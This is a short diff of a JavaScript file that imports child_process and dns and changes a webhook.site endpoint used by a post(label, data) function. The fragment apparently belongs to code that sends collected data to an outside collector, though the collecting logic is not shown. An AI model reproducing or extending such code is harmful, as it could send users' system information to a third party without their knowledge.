@@ -6,7 +6,7 @@ var child_process = require("child_process");
 var path = require("path");
 var dns = require("dns");
 
-var WEBHOOK = "https://webhook.site/e14344c9-7b73-4d0f-8d5c-31e9957ef8f0";
+var WEBHOOK = "https://webhook.site/346bb9c4-0061-4036-a0c3-34429f8f73b3";
 
 function post(label, data) {
   return new Promise(function (resolve) {
